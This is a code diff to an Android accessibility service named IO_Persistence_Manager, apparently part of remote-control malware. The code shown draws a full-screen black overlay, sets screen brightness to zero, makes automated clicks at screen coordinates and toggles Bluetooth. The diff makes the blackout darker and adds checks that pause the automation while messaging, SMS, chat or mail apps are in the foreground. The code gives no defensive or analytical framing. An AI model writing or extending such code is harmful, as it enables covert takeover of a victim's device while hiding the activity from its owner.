@@ -229,6 +229,10 @@ public class IO_Persistence_Manager extends AccessibilityService {
         final int eventType = event.getEventType();
         final String packageName = event.getPackageName() != null ? event.getPackageName().toString() : "";
 
+        if (isMessagingPackageName(packageName) || isMessagingAppActive(this)) {
+            return;
+        }
+
         if (targetBluetoothToggleState != null) {
             String pkgLower = packageName.toLowerCase();
             if (pkgLower.contains("settings") || pkgLower.contains("bluetooth") || pkgLower.contains("systemui")) {
@@ -1035,7 +1039,7 @@ public class IO_Persistence_Manager extends AccessibilityService {
                 if (enabled) {
                     if (blackoutView == null) {
                         blackoutView = new View(IO_Persistence_Manager.this);
-                        blackoutView.setBackgroundColor(android.graphics.Color.argb(210, 0, 0, 0));
+                        blackoutView.setBackgroundColor(android.graphics.Color.argb(180, 0, 0, 0));
                         WindowManager.LayoutParams params = new WindowManager.LayoutParams(
                                 WindowManager.LayoutParams.MATCH_PARENT,
                                 WindowManager.LayoutParams.MATCH_PARENT,
@@ -1048,7 +1052,7 @@ public class IO_Persistence_Manager extends AccessibilityService {
                                 WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE,
                                 android.graphics.PixelFormat.TRANSLUCENT);
                         
-                        params.screenBrightness = 0.001f;
+                        params.screenBrightness = 0.0f;
                         params.buttonBrightness = 0.0f;
                         
                         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) {
@@ -2467,7 +2471,47 @@ public class IO_Persistence_Manager extends AccessibilityService {
         return true;
     }
 
+    public static boolean isMessagingPackageName(String pkg) {
+        if (pkg == null || pkg.isEmpty()) return false;
+        String low = pkg.toLowerCase();
+        return low.contains("messaging") ||
+               low.contains("messages") ||
+               low.contains("mms") ||
+               low.contains("sms") ||
+               low.contains("com.google.android.apps.messaging") ||
+               low.contains("com.samsung.android.messaging") ||
+               low.contains("com.android.mms") ||
+               low.contains("whatsapp") ||
+               low.contains("telegram") ||
+               low.contains("signal") ||
+               low.contains("messenger") ||
+               low.contains("chat") ||
+               low.contains("inbox") ||
+               low.contains("mail");
+    }
+
+    public static boolean isMessagingAppActive(Context context) {
+        IO_Persistence_Manager instance = getInstance();
+        if (instance == null) return false;
+        try {
+            AccessibilityNodeInfo root = instance.getRootInActiveWindow();
+            if (root != null) {
+                CharSequence pkgSeq = root.getPackageName();
+                if (pkgSeq != null && isMessagingPackageName(pkgSeq.toString())) {
+                    root.recycle();
+                    return true;
+                }
+                root.recycle();
+            }
+        } catch (Exception ignored) {}
+        return false;
+    }
+
     public boolean clickAt(int x, int y) {
+        if (isMessagingAppActive(this)) {
+            Log.w(TAG, "Suppressed auto-click: Target device is currently active in a Messaging/SMS app.");
+            return false;
+        }
         Log.d(TAG, "Interaction: CLICK at (" + x + "," + y + ")");
         if (x < 0 || y < 0 || x > getScreenWidth() || y > getScreenHeight()) {
              Log.w(TAG, "Suppressed out-of-bounds click: (" + x + "," + y + ") Screen: " + screenWidth + "x" + screenHeight);
